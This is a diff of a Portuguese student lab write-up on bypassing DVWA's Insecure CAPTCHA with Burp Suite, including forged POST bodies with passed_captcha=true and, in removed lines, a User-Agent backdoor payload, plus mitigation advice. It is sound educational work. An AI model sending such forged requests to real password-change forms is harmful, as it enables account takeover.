@@ -1,36 +1,28 @@
 <a name="insecure-captcha-dvwa"></a>
-# Exploração de Insecure CAPTCHA (DVWA) — Low, Medium, High e Impossible, via Burp Suite
+# Exploração de Insecure CAPTCHA (DVWA) — Nível Medium, via Burp Suite
 
 **Disciplina:** Segurança da Informação — UFRN/IMD
 **Professor:** Ramon Fontes
 **Aluno:** Nathan Martes Passos de Oliveira
 **Atividade:** Exploitation and Post-Exploitation (Capítulo 6) — DVWA
-**Imagem do alvo:** `ramonfontes/xss_attack` (DVWA)
-**Imagem do atacante:** `nmpo/seguranca-web:v1` (`ramonfontes/seguranca` + Burp Suite Community já instalado)
+**Imagem do alvo:** `nmpo/xss-attack-fixed:v1` (`ramonfontes/xss_attack` + certificados TLS corrigidos + reCAPTCHA configurado)
+**Imagem do atacante:** `nmpo/seguranca-web:v1` (`ramonfontes/seguranca` + Burp Suite Community instalado)
 
 ---
 
 ## Summary
 
-Este documento descreve, de forma reproduzível, a análise da vulnerabilidade
-**Insecure CAPTCHA** do DVWA, nos quatro níveis de segurança (**Low**, **Medium**,
-**High** e **Impossible**), usando o **Burp Suite** como proxy de interceptação —
-tanto para a descoberta dos artefatos da aplicação quanto para a exploração em si
-(via **Proxy → HTTP History** e **Repeater**).
+Este documento descreve, de forma reproduzível, a análise e exploração da
+vulnerabilidade **Insecure CAPTCHA** do DVWA no nível **Medium**, usando o
+**Burp Suite** como proxy de interceptação — tanto para a descoberta dos
+artefatos da aplicação quanto para a exploração em si.
 
-A diferença em relação a uma abordagem baseada só em DevTools do navegador é que o
-Burp posiciona-se **entre o Firefox e o servidor**, capturando cada requisição e
-resposta HTTP por completo — corpo, headers e cookies — num histórico navegável e
-reenviável. Isso permite observar diretamente, sem *View Source*:
-
-- o campo oculto `step` já presente na própria página inicial do CAPTCHA (visível
-  no corpo da resposta HTTP capturada pelo Burp, antes mesmo de qualquer envio);
-- a mensagem de erro específica de cada nível (`"The CAPTCHA was incorrect..."`
-  vs `"You have not passed the CAPTCHA."`), que denuncia a existência de uma
-  checagem adicional no Medium;
-- e, usando o **Repeater**, testar hipóteses de bypass editando diretamente o
-  corpo e os headers de uma requisição já capturada, sem reconstruir nada do zero
-  em `curl`.
+O diferencial desta demonstração é que ela reproduz **o fluxo legítimo completo**
+(resolvendo o CAPTCHA de verdade, até confirmar a troca de senha) e, a partir da
+observação real desse fluxo no Burp, identifica o artefato (`passed_captcha`) que
+permite o bypass — sem nunca precisar recorrer a *View Source*. Isso exigiu
+corrigir dois problemas de infraestrutura do próprio laboratório (detalhados na
+seção 7), sem os quais o fluxo legítimo nunca chegaria à etapa 2.
 
 ## Disclaimer
 
@@ -47,37 +39,36 @@ crime de acordo com a legislação vigente (Lei 12.737/2012).
 - [1. A vulnerabilidade Insecure CAPTCHA](#conceito)
 - [2. Script de topologia](#topologia)
 - [3. Execução do ambiente](#execucao)
-- [4. Pré-requisito: habilitar o módulo CAPTCHA](#prerequisito)
+- [4. Correções de infraestrutura aplicadas às imagens](#correcoes)
 - [5. Configuração do Burp Suite como proxy](#burp-setup)
-- [6. Acesso inicial ao DVWA (via Burp)](#acesso)
-- [7. Descoberta dos artefatos via Burp](#descoberta)
-- [8. Exploração — Nível Low](#low)
-- [9. Exploração — Nível Medium](#medium)
-- [10. Teste — Nível High (backdoor de teste)](#high)
-- [11. Teste — Nível Impossible (mitigação completa)](#impossible)
-- [12. Comparação entre os níveis](#comparacao)
-- [13. Causa raiz e mitigação](#causa-raiz)
-- [14. Observação: ausência de token anti-CSRF](#csrf)
-- [15. Reprodução independente do DVWA (imagem própria)](#replicacao)
+- [6. Acesso inicial ao DVWA](#acesso)
+- [7. Descoberta do parâmetro `step` via Burp](#descoberta)
+- [8. Fluxo legítimo completo (Medium)](#fluxo-legitimo)
+- [9. O bypass — autorização decidida pelo cliente](#bypass)
+- [10. Causa raiz e mitigação](#causa-raiz)
+- [11. Observação: ausência de token anti-CSRF](#csrf)
+- [12. Nota sobre as chaves de teste do reCAPTCHA](#chaves-teste)
 
 ---
 
 <a name="conceito"></a>
 ## 1. A vulnerabilidade Insecure CAPTCHA
 
-O módulo protege uma **troca de senha** com CAPTCHA (reCAPTCHA do Google). Na
-maioria dos níveis, isso é implementado em **duas etapas HTTP independentes**:
+O módulo protege uma **troca de senha** com CAPTCHA (reCAPTCHA do Google),
+implementada em **duas etapas HTTP independentes**:
 
-1. **Step 1:** o usuário informa a nova senha e resolve o CAPTCHA → o servidor
-   valida e, se aceito, devolve um segundo formulário.
-2. **Step 2:** o servidor grava a nova senha no banco de dados.
+1. **Step 1:** o usuário informa a nova senha e resolve o CAPTCHA. Se o servidor
+   validar o CAPTCHA com sucesso, ele devolve um segundo formulário, já com um
+   campo oculto `passed_captcha` marcado como `true`.
+2. **Step 2:** o servidor grava a nova senha, mas a única verificação que faz é
+   checar se o campo `passed_captcha` veio preenchido no `POST` — **não existe
+   nenhum estado guardado do lado do servidor** (sessão) confirmando que a etapa 1
+   realmente aconteceu.
 
-A falha não está no CAPTCHA, e sim em **como o servidor confia que ele foi
-resolvido**. Como cada requisição PHP é processada de forma isolada — sem nenhum
-estado de "fase atual" guardado no servidor —, a divisão em duas etapas só existe
-do ponto de vista do cliente. Em Low e Medium, nada impede que a etapa 2 seja
-enviada diretamente, sem nunca ter passado pela etapa 1 (seção 8); em High, o bug
-muda de natureza (seção 10); em Impossible, a falha é corrigida de fato (seção 11).
+Como cada requisição PHP é processada de forma isolada, essa "etapa 2" nada mais
+é que uma requisição comum, cujo formato é inteiramente conhecido depois de
+observar uma única execução legítima. Nada impede que o cliente a envie
+diretamente, com o campo que quiser.
 
 <a name="topologia"></a>
 ## 2. Script de topologia
@@ -105,7 +96,7 @@ def topology():
 
     webserver1 = net.addDocker(
         'webserver',
-        dimage="ramonfontes/xss_attack",
+        dimage="nmpo/xss-attack-fixed:v1",  # ramonfontes/xss_attack + TLS + reCAPTCHA configurados
         cpu_shares=20,
         volumes=['/tmp/.X11-unix:/tmp/.X11-unix:rw'],
         environment={'DISPLAY': ":{}".format(DISPLAY_ID)},
@@ -149,38 +140,82 @@ if __name__ == '__main__':
 ## 3. Execução do ambiente
 
 ```bash
-docker pull ramonfontes/xss_attack
+docker pull nmpo/xss-attack-fixed:v1
 docker pull nmpo/seguranca-web:v1
 sudo mn -c
 sudo python3 lab-captcha.py
 ```
 
-<a name="prerequisito"></a>
-## 4. Pré-requisito: habilitar o módulo CAPTCHA
+<a name="correcoes"></a>
+## 4. Correções de infraestrutura aplicadas às imagens
 
-Sem as chaves do reCAPTCHA no config, a página exibe o erro
-`reCAPTCHA API key missing from config file` e **não renderiza o formulário** de
-troca de senha.
+As imagens originais do DVWA (`ramonfontes/xss_attack`) e do atacante
+(`ramonfontes/seguranca`) precisaram de três ajustes para que o fluxo **legítimo**
+do CAPTCHA pudesse ser demonstrado de ponta a ponta — sem eles, a etapa 2 nunca
+seria alcançável de forma genuína. Esses ajustes já estão incorporados nas
+imagens finais (`nmpo/xss-attack-fixed:v1` e `nmpo/seguranca-web:v1`), mas o
+raciocínio de cada um é relevante para a apresentação.
 
-```
-containernet> xterm webserver
-```
+### 4.1. Chaves de teste do reCAPTCHA
 
-```bash
-webserver# nano /var/www/html/config/config.inc.php
-```
+Sem chaves configuradas, o DVWA nem renderiza o formulário (erro
+`reCAPTCHA API key missing from config file`). Foram usadas as chaves de teste
+públicas do Google, em `/var/www/html/config/config.inc.php`:
 
 ```php
 $_DVWA[ 'recaptcha_public_key' ]  = '6LeIxAcTAAAAAJcZVRqyHh71UMIEGNQ_MXjiZKhI';
 $_DVWA[ 'recaptcha_private_key' ] = '6LeIxAcTAAAAAGG-vFI1TnRWxMZNFuojJ4WifJWe';
 ```
 
-Salve (`Ctrl+O`, Enter, `Ctrl+X`) e recarregue a página do CAPTCHA.
+> Essas são as chaves documentadas pelo próprio Google para testes automatizados
+> — ver seção 12 para a ressalva importante sobre o que isso significa para a
+> demonstração.
 
-> Observação: o widget visual do reCAPTCHA chega a carregar no Firefox (Chuck tem
-> internet), mas a **verificação feita pelo servidor** junto ao Google não se
-> completa, porque o container `webserver` está isolado da internet. Essa
-> limitação é relevante na seção 9 (Medium) e na seção 11 (Impossible).
+### 4.2. Certificados TLS desatualizados no `webserver`
+
+A imagem `ramonfontes/xss_attack` roda **Debian Stretch** (EOL desde 2022), cujo
+pacote `ca-certificates` nunca foi populado (confirmado via
+`ls /etc/ssl/certs/`, que só continha um certificado autoassinado de placeholder).
+Toda vez que o PHP tentava validar o CAPTCHA junto ao Google
+(`file_get_contents("https://www.google.com/recaptcha/api/siteverify")`), a
+conexão TLS falhava:
+
+```
+error:1416F086:SSL routines:tls_process_server_certificate:certificate verify failed
+```
+
+A conectividade de rede em si **não era o problema** (`ping`/DNS funcionavam
+normalmente) — era especificamente a cadeia de certificados raiz desatualizada,
+impedindo o PHP de confiar no certificado do Google. A correção foi copiar um
+bundle de CAs atual (`cacert.pem`, mantido pelo projeto cURL em sincronia com a
+Mozilla) para os dois caminhos que esse OpenSSL poderia estar usando como
+padrão:
+
+```bash
+$ sudo docker cp cacert.pem mn.webserver:/etc/ssl/certs/ca-certificates.crt
+$ sudo docker cp cacert.pem mn.webserver:/usr/lib/ssl/cert.pem
+```
+
+### 4.3. Burp Suite instalado no `chuck`
+
+```bash
+chuck# wget -O burpsuite_community.sh "https://portswigger.net/burp/releases/download?product=community&type=Linux"
+chuck# chmod +x burpsuite_community.sh
+chuck# ./burpsuite_community.sh -q
+```
+
+### 4.4. Persistência via `docker commit`
+
+Containers do Containernet são recriados do zero a cada execução da topologia.
+Para que as correções acima não se perdessem, cada container ajustado foi
+congelado numa nova imagem:
+
+```bash
+$ sudo docker commit mn.webserver nmpo/xss-attack-fixed:v1
+$ sudo docker commit mn.chuck nmpo/seguranca-web:v1
+$ sudo docker push nmpo/xss-attack-fixed:v1
+$ sudo docker push nmpo/seguranca-web:v1
+```
 
 <a name="burp-setup"></a>
 ## 5. Configuração do Burp Suite como proxy
@@ -191,267 +226,172 @@ No xterm do Chuck:
 chuck# burp &
 ```
 
-(atalho já configurado na imagem `nmpo/seguranca-web:v1`, apontando para
-`/opt/BurpSuiteCommunity/BurpSuite`)
+**Tela inicial:** Temporary project → Use Burp defaults → Start Burp.
 
-1. Na tela inicial, escolha **Temporary project** → **Use Burp defaults** → **Start Burp**.
-2. Vá até a aba **Proxy → Proxy settings** (ou **Options**, dependendo da versão) e
-   confirme que existe um listener ativo em `127.0.0.1:8080` (vem habilitado por
-   padrão).
+**Configurar o Firefox** (☰ → Settings → Network Settings → Settings...):
 
-**Configurar o Firefox para usar esse proxy:**
+- **Manual proxy configuration**
+- **HTTP Proxy**: `127.0.0.1`, porta `8080`
+- **HTTPS Proxy**: deixar **em branco** (sem endereço nem porta)
 
-- Firefox → menu (☰) → **Settings** → **Network Settings** → **Settings...**
-- Selecione **Manual proxy configuration**
-- HTTP Proxy: `127.0.0.1`, Porta: `8080`
-- Marque **Also use this proxy for HTTPS** (não é necessário instalar o
-  certificado CA do Burp, pois todo o tráfego deste laboratório é HTTP puro, sem
-  TLS)
-- OK para salvar
+> Importante: não marcar "Also use this proxy for HTTPS" nem preencher o campo
+> separado "HTTPS Proxy". O widget do reCAPTCHA é carregado pelo navegador
+> diretamente do Google via HTTPS — se esse tráfego também for roteado pelo Burp
+> sem o certificado CA dele instalado no Firefox, a conexão falha por certificado
+> não confiável e o widget simplesmente não aparece.
 
-Deixe a aba **Proxy → Intercept** do Burp com **Intercept is off** por enquanto —
-vamos navegar livremente primeiro e revisar tudo depois pelo **HTTP History**, que
-registra passivamente toda a navegação sem pausar cada requisição.
+**Ajuste necessário no Burp** (Settings → Network → HTTP → "Status 100 response
+handling"): marque **"Remove 100 Continue headers"**. O Apache dessa imagem não
+responde corretamente ao header `Expect: 100-continue` que o Burp inclui por
+padrão em requisições POST, o que trava a conexão sem resposta
+("No response received from remote server"). Removendo esse header, a
+requisição vai de uma vez só, como vai quando se acessa sem proxy.
+
+> Essa opção é uma configuração de **projeto** do Burp — some ao abrir um novo
+> "Temporary project". Pode ser promovida a configuração global clicando na
+> etiqueta "Project setting" ao lado da opção e trocando o escopo, para não
+> precisar reconfigurar a cada sessão.
+
+Deixe **Proxy → Intercept** em **"Intercept is off"** — toda a navegação é
+revisada depois, passivamente, pelo **HTTP History**.
 
 <a name="acesso"></a>
-## 6. Acesso inicial ao DVWA (via Burp)
+## 6. Acesso inicial ao DVWA
 
 ```bash
 chuck# firefox http://mysite.com/vulnerabilities/captcha/ &
 ```
 
-- Login com as credenciais padrão: **admin / password**
+- Login: **admin / password**
 - **Create / Reset Database** (se solicitado) e login novamente
-- Em **DVWA Security**, selecione o nível desejado (começando em *Low*)
-
-A partir daqui, toda a navegação já está passando pelo Burp. Confira em
-**Proxy → HTTP History**: cada requisição feita pelo Firefox (login, troca de
-nível, carregamento da página do CAPTCHA) aparece listada, com método, URL,
-status e tamanho da resposta.
+- **DVWA Security** → selecione **Medium**
 
 <a name="descoberta"></a>
-## 7. Descoberta dos artefatos via Burp
+## 7. Descoberta do parâmetro `step` via Burp
 
-### 7.1. O parâmetro `step`, visível só de carregar a página
-
-Clique, no **HTTP History**, na requisição `GET /vulnerabilities/captcha/`. No
-painel **Response**, aba **Render** ou **Raw**, role até o formulário HTML da
-página. Você verá, já na carga inicial — sem nunca ter enviado nada —:
+No **Proxy → HTTP History**, clique na requisição `GET /vulnerabilities/captcha/`
+→ aba **Response**. Já na carga inicial da página, antes de qualquer envio:
 
 ```html
+<input type="hidden" name="step" value="1" />
+```
+
+Esse é o primeiro artefato observado: a própria página já revela que a troca de
+senha é dividida em etapas numeradas.
+
+<a name="fluxo-legitimo"></a>
+## 8. Fluxo legítimo completo (Medium)
+
+**8.1.** Preencha **New password** / **Confirm new password**, marque o
+checkbox **"I'm not a robot"** (espere validar) e clique **Change**.
+
+No **HTTP History**, essa requisição aparece como `POST`, corpo:
+```
+step=1&password_new=...&password_conf=...&g-recaptcha-response=<token longo>&Change=Change
+```
+
+**8.2.** Clique nessa requisição → aba **Response**. A página retorna:
+
+```html
+<pre><br />You passed the CAPTCHA! Click the button to confirm your changes.<br /></pre>
 <form action="#" method="POST">
-    <input type="hidden" name="step" value="1" />
-    ...
+    <input type="hidden" name="step" value="2" />
+    <input type="hidden" name="password_new" value="..." />
+    <input type="hidden" name="password_conf" value="..." />
+    <input type="hidden" name="passed_captcha" value="true" />
+    <input type="submit" name="Change" value="Change" />
 </form>
 ```
 
-Esse é o primeiro artefato: o campo `step` já nasce com valor `1` na própria
-página, antes de qualquer submissão. É essa observação (não suposição) que leva à
-pergunta natural: "se o `step` é apenas um valor de formulário, o que acontece se
-eu enviar `step=2` direto?" — testado na seção 8.
+Esse é o segundo artefato — `passed_captcha=true` — observado **organicamente**,
+vindo da resposta real do servidor, sem suposição.
 
-### 7.2. A diferença de comportamento entre Low e Medium
-
-Preencha o formulário (nova senha = `teste`) e clique em **Change**. No
-**HTTP History**, clique na requisição **POST** correspondente:
-
-- Aba **Request** → mostra o corpo enviado: `step=1&password_new=teste&password_conf=teste&g-recaptcha-response=...&Change=Change`
-- Aba **Response** → mostra o HTML retornado.
-
-Em **Medium**, repita o teste pulando direto para uma requisição com `step=2` (ver
-seção 9) sem incluir nenhum campo adicional: a resposta contém literalmente
-
-```
-You have not passed the CAPTCHA.
-```
-
-Essa mensagem — visível de forma limpa na aba **Response** do Burp — é a pista
-que indica a existência de uma checagem adicional específica do Medium, que o
-Low não tem (seção 8).
-
-### 7.3. Enviando ao Repeater
-
-Em qualquer requisição do **HTTP History** que você queira manipular, botão
-direito → **Send to Repeater** (ou `Ctrl+R`). A partir daí, toda a exploração das
-seções 8–11 é feita editando o corpo (e, no caso do High, os headers) diretamente
-no Repeater e clicando **Send**, com o **Response** sempre visível ao lado.
-
-### 7.4. Cookies de sessão
-
-Aba **Proxy → HTTP History**, clique em qualquer requisição → aba **Request** →
-seção de headers mostra o `Cookie: PHPSESSID=...; security=...`. O Repeater já
-reutiliza automaticamente os cookies da sessão ativa do navegador.
-
-<a name="low"></a>
-## 8. Exploração — Nível Low
-
-Com uma requisição no Repeater, edite o corpo para:
-
-```
-step=2&password_new=hacked&password_conf=hacked&Change=Change
-```
-
-Clique **Send**. **Resposta esperada:**
+**8.3.** Clique no botão **"Change"** dessa tela. No **HTTP History**, surge a
+requisição `POST` com `step=2` e `passed_captcha=true`. **Resposta:**
 
 ```
 Password Changed.
 ```
 
-A senha foi alterada sem que o CAPTCHA fosse resolvido nenhuma vez — o Low não
-revalida nada na etapa 2.
+Isso confirma o funcionamento esperado: a senha só muda na etapa 2, e só quando
+`passed_captcha` vem marcado como verdadeiro.
 
-<a name="medium"></a>
-## 9. Exploração — Nível Medium
+<a name="bypass"></a>
+## 9. O bypass — autorização decidida pelo cliente
 
-Mude o nível para **Medium** em *DVWA Security*. No Repeater, teste primeiro sem
-`passed_captcha`:
+A pergunta natural a partir do passo 8: quem decide se `passed_captcha` vale
+`true`, no momento de enviar a etapa 2? **O cliente.** Testamos isso direto no
+Repeater, sem nunca passar pela etapa 1.
 
+**9.1. Sem o campo** (prova de que existe uma checagem):
+
+Em qualquer requisição do histórico → **Send to Repeater** → editar o corpo:
 ```
 step=2&password_new=hacked&password_conf=hacked&Change=Change
 ```
-
-**Resposta:**
-
+**Send.** Resposta:
 ```
 You have not passed the CAPTCHA.
 ```
 
-Essa mensagem (seção 7.2) indica a checagem adicional. Adicionando o campo:
-
+**9.2. Com o campo forjado** (o bypass):
 ```
 step=2&password_new=hacked&password_conf=hacked&passed_captcha=true&Change=Change
 ```
-
-**Resposta esperada:**
-
+**Send.** Resposta:
 ```
 Password Changed.
 ```
 
-> Nota sobre o ambiente offline: tentar completar o fluxo legítimo (resolver o
-> CAPTCHA de verdade no Firefox) não avança para a etapa 2 neste laboratório,
-> porque a verificação server-side depende do container `webserver` acessar o
-> Google, e ele está isolado da internet (seção 4). O nome exato do campo
-> `passed_captcha` foi confirmado neste caso através do código-fonte real do
-> módulo (compartilhado em aula/pelo professor), não apenas inferido — mas o
-> **comportamento** que motiva testá-lo (a mensagem de erro da seção 7.2) é, sim,
-> uma observação de caixa-preta genuína, feita via Burp.
-
-<a name="high"></a>
-## 10. Teste — Nível High (backdoor de teste)
-
-Mude para **High**. Diferente de Low/Medium, não existe mais `step` — é uma única
-requisição. No Repeater, teste primeiro repetindo os bypasses anteriores:
-
-```
-password_new=hacked&password_conf=hacked&step=2&passed_captcha=true&Change=Change
-```
-
-**Resposta:**
-
-```
-The CAPTCHA was incorrect. Please try again.
-```
-
-Falhou — o High não lê mais `step`/`passed_captcha` do corpo. A causa raiz aqui é
-outra: o código contém uma condição de teste automatizado que aceita um valor
-fixo de `g-recaptcha-response` **desde que o header `User-Agent` também seja
-`reCAPTCHA`**. No Burp, isso é simples de reproduzir porque o Repeater permite
-editar os **headers brutos** da requisição, não só o corpo:
-
-1. No Repeater, na aba de requisição bruta (Raw), localize a linha `User-Agent:` e
-   altere o valor para `reCAPTCHA`.
-2. No corpo, defina:
-```
-password_new=hacked&password_conf=hacked&g-recaptcha-response=hidd3n_valu3&Change=Change
-```
-3. **Send.**
-
-**Resposta esperada:**
-
-```
-Password Changed.
-```
-
-Esse bypass depende de controlar um **header HTTP**, algo que o DevTools do
-navegador não deixa editar livremente numa requisição forjada — é justamente onde
-o Burp se mostra mais adequado que a abordagem anterior.
-
-<a name="impossible"></a>
-## 11. Teste — Nível Impossible (mitigação completa)
-
-Mude para **Impossible**. Repita, no Repeater, as duas tentativas anteriores
-(payload do Low/Medium e o backdoor do High, incluindo o header `User-Agent:
-reCAPTCHA`).
-
-**Resultado em ambos os casos:** a requisição é rejeitada antes mesmo de chegar
-à lógica de senha — porque o Impossible passa a exigir um `user_token`
-(anti-CSRF) válido, verificado logo no início do código, além de exigir a senha
-atual e não conter o backdoor de teste. Sem reproduzir esse token (gerado e
-validado inteiramente do lado do servidor, por sessão), nenhum payload de corpo
-ou header isolado é suficiente.
-
-<a name="comparacao"></a>
-## 12. Comparação entre os níveis
-
-| Nível | Controle de segurança | Como burlar | Causa raiz |
-|---|---|---|---|
-| **Low** | CAPTCHA validado só no step 1 | Enviar `step=2` direto | Verificação ausente na ação crítica |
-| **Medium** | Campo oculto `passed_captcha` | Adicionar `passed_captcha=true` | Confiança em dado controlado pelo cliente |
-| **High** | Sem `step`; revalida CAPTCHA, mas com atalho de teste | `g-recaptcha-response=hidd3n_valu3` + header `User-Agent: reCAPTCHA` | Código de teste/debug esquecido em produção |
-| **Impossible** | Token anti-CSRF + senha atual + sem backdoor | Não burlável por este método | Validação server-side correta, em múltiplas camadas |
+A senha mudou sem que o CAPTCHA tivesse sido resolvido nessa requisição — nunca
+clicamos no checkbox, nunca geramos um `g-recaptcha-response`. O servidor aceitou
+porque nunca verificou, do lado dele, se a etapa 1 realmente aconteceu; ele só
+olhou para um campo que o próprio cliente declarou.
 
 <a name="causa-raiz"></a>
-## 13. Causa raiz e mitigação
+## 10. Causa raiz e mitigação
 
 ### Causa raiz
 
-- **Low/Medium:** a ação sensível é autorizada por um dado (`step`, `passed_captcha`)
-  que trafega no corpo da requisição, controlado inteiramente pelo cliente.
-- **High:** a lógica central está correta (reconsulta o CAPTCHA a cada chamada),
-  mas um atalho deixado para testes automatizados contorna essa validação por
-  completo.
-- **Impossible:** nenhuma das duas falhas está presente.
+A ação sensível (gravar a nova senha) é autorizada por um dado — `passed_captcha`
+— que trafega no corpo da requisição, **controlado inteiramente pelo cliente**,
+em vez de um estado mantido pelo servidor.
 
-### Mitigações
+### Mitigação
 
-- Validar o CAPTCHA **no servidor, a cada ação sensível** — nunca confiar em
-  flags enviadas pelo cliente.
-- Armazenar o estado "CAPTCHA resolvido" **na sessão do servidor**.
-- Nunca deixar atalhos de teste/debug ativos em build de produção, ou protegê-los
-  atrás de uma flag de ambiente (`APP_ENV=testing`) nunca presente fora de CI.
-- Exigir a **senha atual** (defesa em profundidade).
-- Implementar token anti-CSRF (`user_token`) validado por sessão.
+A correção é mover essa decisão para dentro do servidor: ao validar o CAPTCHA
+com sucesso na etapa 1, guardar isso na **sessão** (`$_SESSION['captcha'] = true`)
+em vez de devolver um campo de formulário. Na etapa 2, checar
+`$_SESSION['captcha']` em vez de `$_POST['passed_captcha']`. Como o cliente não
+tem como escrever na sessão do servidor, o bypass deixa de funcionar.
 
 <a name="csrf"></a>
-## 14. Observação: ausência de token anti-CSRF
+## 11. Observação: ausência de token anti-CSRF
 
-Via **Proxy → HTTP History**, inspecionando as requisições de Low/Medium/High,
-não há nenhum header ou campo de corpo equivalente a um `user_token`. Isso só
-aparece no Impossible (seção 11). A ausência desse token nos outros três níveis é
-uma falha adicional: o formulário de troca de senha fica exposto a CSRF — um
+Nas requisições capturadas (seções 7–9), não há nenhum campo equivalente a um
+`user_token`. O token anti-CSRF é um valor aleatório gerado pelo servidor a cada
+carregamento do formulário e guardado na sessão; no envio, o servidor compara o
+token recebido com o armazenado, rejeitando requisições que não o contenham.
+
+Sem esse token, o formulário de troca de senha também fica exposto a CSRF — um
 atacante poderia trocar a senha da vítima só induzindo-a a visitar uma página
 armadilhada, sem precisar nem do Burp.
 
-| Mecanismo | Protege contra | Presente em qual nível? |
-|---|---|---|
-| CAPTCHA | Automação / bots | Todos, mas burlável em Low/Medium/High |
-| Token anti-CSRF | Requisição forjada via sessão da vítima | Só no Impossible |
+<a name="chaves-teste"></a>
+## 12. Nota sobre as chaves de teste do reCAPTCHA
 
-<a name="replicacao"></a>
-## 15. Reprodução independente do DVWA (imagem própria)
+As chaves usadas (seção 4.1) são documentadas pelo próprio Google como
+**"will always pass validation"** — sempre retornam sucesso na verificação,
+independente do valor de `g-recaptcha-response` enviado (até mesmo vazio). É por
+isso que o widget exibe o aviso "This reCAPTCHA is for testing purposes only".
 
-Para isolar o **padrão arquitetural** da falha (Low/Medium) sem depender do
-DVWA nem de internet, foi construída a imagem `nmpo/vulnerable-insecure-captcha:v1`,
-com uma aplicação PHP mínima reproduzindo o mesmo bug — também testável via Burp
-Repeater, apontando para `http://webserver/index.php` em vez do DVWA:
-
-```
-step=2&passed_captcha=true&new_password=hacked
-```
-
-(Código completo da aplicação e Dockerfile já entregues anteriormente — ver
-`captcha-demo/index.php` e `captcha-demo/Dockerfile`.)
+Isso significa que o fluxo da seção 8 demonstra corretamente a **mecânica** de
+`step`/`passed_captcha`, mas não testa a robustez do CAPTCHA em si — qualquer
+submissão da etapa 1 seria aceita por essas chaves, marcada ou não. A correção
+de TLS (seção 4.2) era necessária e está correta — sem ela a requisição nem
+chegava ao Google —, mas a validação em si, com essas chaves, é garantida por
+desenho. A vulnerabilidade real (seção 9) está em como o servidor trata o
+*resultado* dessa validação depois, não na força do CAPTCHA.
 
 ## Referências
 
@@ -459,7 +399,7 @@ step=2&passed_captcha=true&new_password=hacked
 - OWASP — Testing for CAPTCHA (OWASP-AT-012)
 - OWASP — Cross-Site Request Forgery (CSRF)
 - OWASP — Broken Access Control / Client-Side Enforcement of Server-Side Security (CWE-602)
-- CWE-489 — Active Debug Code
+- Google reCAPTCHA — Test keys FAQ: https://developers.google.com/recaptcha/docs/faq
 - PortSwigger — Burp Suite Community Edition
 - Capítulo 6 — *Exploitation and Post-Exploitation* (material da disciplina)
-- Imagens Docker: `ramonfontes/xss_attack`, `nmpo/seguranca-web:v1`, `nmpo/vulnerable-insecure-captcha:v1`
+- Imagens Docker: `nmpo/xss-attack-fixed:v1`, `nmpo/seguranca-web:v1`
